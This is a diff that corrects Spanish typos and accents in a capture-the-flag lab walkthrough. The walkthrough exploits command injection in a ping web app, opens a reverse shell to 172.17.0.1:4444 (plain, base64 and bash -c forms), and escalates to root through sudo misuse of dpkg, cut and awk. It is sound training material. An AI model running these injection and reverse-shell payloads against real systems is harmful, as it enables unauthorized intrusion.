@@ -59,12 +59,12 @@ Host Exposure Summary
 
 Podemos observar que tenemos varios puertos abiertos y los 3 son para web.
 - `80` servicio para web
-- `443` servicio weeb seguro
+- `443` servicio web seguro
 - `5000` servicio web o aplicación web mediante **Python**
 
-Veamos que nos encontramos en la web.
+Veamos qué nos encontramos en la web.
 
-Tanto en el puerto `80` como en el `443` solo nos encontramos con la pagina por defecto de `Apache` para *Ubuntu*.
+Tanto en el puerto `80` como en el `443` solo nos encontramos con la página por defecto de `Apache` para *Ubuntu*.
 
 Pero en el puerto `5000` nos encontramos con una aplicación para realizar un `ping` así que empezaremos por ver el tipo de resultados que nos arroja.
 
@@ -84,7 +84,7 @@ Por lo que es posible que podamos concatenar comandos a esta petición.
 ping -c 4 $HOST && whoai
 ```
 
-Y el resultado es.
+Y el resultado es:
 
 ```bash
 PING localhost (::1) 56 data bytes
@@ -99,7 +99,7 @@ rtt min/avg/max/mdev = 0.014/0.018/0.020/0.002 ms
 freddy
 ```
 
-Perfecto, el comando a funcionado y nos ha indicado el usuario `freddy`.
+Perfecto, el comando ha funcionado y nos ha indicado el usuario `freddy`.
 
 Probemos otro comando.
 
@@ -145,25 +145,25 @@ Pues parece que no tenemos limitaciones a la hora de insertar comandos desde est
 localhost && /bin/bash -i >& /dev/tcp/172.17.0.1/4444 0>&1
 ```
 
-Pero el resultado nos da que pensar puesto que no es el esperado pero si revelador.
+Pero el resultado nos da qué pensar puesto que no es el esperado pero sí revelador.
 
 ```bash
 Command 'ping -c 4 localhost && /bin/bash -i >& /dev/tcp/172.17.0.1/4444 0>&1' returned non-zero exit status 2.
 ```
 
-Parece que no le ha gustado como esta indicado el comando, así que probaremos con varias formas, empezamos con las `'` para ver si podemos encerrar el comando, pero sin éxito, así que procederemos a realizar una codificación en `base64` ya que es muy posible que la interpretación no escape bien algún carácter.
+Parece que no le ha gustado cómo está indicado el comando, así que probaremos con varias formas, empezamos con las `'` para ver si podemos encerrar el comando, pero sin éxito, así que procederemos a realizar una codificación en `base64` ya que es muy posible que la interpretación no escape bien algún carácter.
 
 ```bash
 localhost && L2Jpbi9iYXNoIC1pID4mIC9kZXYvdGNwLzE3Mi4xNy4wLjEvNDQ0NCAwPiYx
 ```
 
-Pero tampoco funciono, pero me acorde de otra manera de hacerlo.
+Pero tampoco funcionó, pero me acordé de otra manera de hacerlo.
 
 ```bash
 localhost && bash -c '/bin/sh -i >& /dev/tcp/172.17.0.1/4444 0>&1'
 ```
 
-Usamos `bash -c` para que sea el propio interprete del sistema el que lance el comando y no la aplicación web, de esta manera obtenemos acceso a la maquina.
+Usamos `bash -c` para que sea el propio intérprete del sistema el que lance el comando y no la aplicación web, de esta manera obtenemos acceso a la máquina.
 
 ```bash
  penelope -p 4444   
@@ -177,7 +177,7 @@ Usamos `bash -c` para que sea el propio interprete del sistema el que lance el c
 freddy@83184ac2b6d4:~$ 
 ```
 
-Ahora es cuando toca una escalada de privilegios, veamos que encontramos.
+Ahora es cuando toca una escalada de privilegios, veamos qué encontramos.
 
 ```bash
 freddy@83184ac2b6d4:~$ sudo -l
@@ -189,15 +189,15 @@ User freddy may run the following commands on 83184ac2b6d4:
 freddy@83184ac2b6d4:~$ 
 ```
 
-Parece que va a ser rápido puesto que tenemos permisos para usar `dpkg` como **bobby**, veamos que dice [GTFOBins](https://gtfobins.org/gtfobins/dpkg/#shell) al respecto.
+Parece que va a ser rápido puesto que tenemos permisos para usar `dpkg` como **bobby**, veamos qué dice [GTFOBins](https://gtfobins.org/gtfobins/dpkg/#shell) al respecto.
 
 ```bash
 sudo -u bobby /usr/bin/dpkg -l
 ```
 
-Con este comando se nos mostrara unza sección interactiva y por eso pulsaremos la combinación de teclas `SHIFT + 1` para indicar `!` .
+Con este comando se nos mostrará una sesión interactiva y por eso pulsaremos la combinación de teclas `SHIFT + 1` para indicar `!` .
 
-En el `prompt` que se nos muestra escribiremos `/bin/bash` para obtener una `shell` como `bobby`, ahora veamos que nos aporta este usuario.
+En el `prompt` que se nos muestra escribiremos `/bin/bash` para obtener una `shell` como `bobby`, ahora veamos qué nos aporta este usuario.
 
 ```bash
 bobby@83184ac2b6d4:/home/freddy$ sudo -l
@@ -222,7 +222,7 @@ User gladys may run the following commands on 83184ac2b6d4:
 gladys@83184ac2b6d4:/home/freddy$ 
 ```
 
-Bueno otro mas, ahora `chocolatito`.
+Bueno, otro más, ahora `chocolatito`.
 
 Pero para cambiar a este usuario tenemos que usar `cut` por consiguiente necesitamos un fichero, esto nos da a pensar que hay un fichero con contraseñas, así que tendremos que buscarlo.
 
@@ -233,7 +233,7 @@ gladys@83184ac2b6d4:/home/freddy$ find / -user chocolatito 2>/dev/null
 gladys@83184ac2b6d4:/home/freddy$
 ```
 
-Parece que hemos encontrado lo que buscamos, ahora solo queda usar `cut` para que hay en `chocolatitocontraseña.txt`.
+Parece que hemos encontrado lo que buscamos, ahora solo queda usar `cut` para ver qué hay en `chocolatitocontraseña.txt`.
 
 ```bash
 gladys@83184ac2b6d4:/home/freddy$ sudo -u chocolatito /usr/bin/cut -d "" -f1 "/opt/chocolatitocontraseña.txt"
@@ -241,7 +241,7 @@ chocolatitopassword
 gladys@83184ac2b6d4:/home/freddy$ 
 ```
 
-Ahora ya nos conectamos como `chocolatito` y veamos que nos encontramos.
+Ahora ya nos conectamos como `chocolatito` y veamos qué nos encontramos.
 
 ```bash
 gladys@83184ac2b6d4:/home/freddy$ su chocolatito
@@ -269,7 +269,7 @@ User chocolatito may run the following commands on 83184ac2b6d4:
 chocolatito@83184ac2b6d4:~$ 
 ```
 
-Ahora toca pasar a `theboss`, veamos que sigue.
+Ahora toca pasar a `theboss`, veamos qué sigue.
 
 ```bash
 chocolatito@83184ac2b6d4:~$ sudo -u theboss awk 'BEGIN {system("/bin/bash")}'
@@ -296,8 +296,8 @@ root@83184ac2b6d4:~# ls
 root@83184ac2b6d4:~# 
 ```
 
-Y con este paso final ya somo **root**
+Y con este paso final ya somos **root**
 
 ### Conclusión
 
-Este laboratorio aunque esta marcado como `Medio` en dificultad no termina de llegar ser del todo, si que es cierto que la primera parte se puede complicar por tener que meter un comando en medio de otro pero en definitiva es muy repetitivo a la hora de las escaladas es todo muy repetitivo, sin cambios y algo largo.
+Este laboratorio, aunque está marcado como `Medio` en dificultad no termina de llegar a serlo del todo, sí que es cierto que la primera parte se puede complicar por tener que meter un comando en medio de otro pero en definitiva es muy repetitivo a la hora de las escaladas, todo muy igual, sin cambios y algo largo.
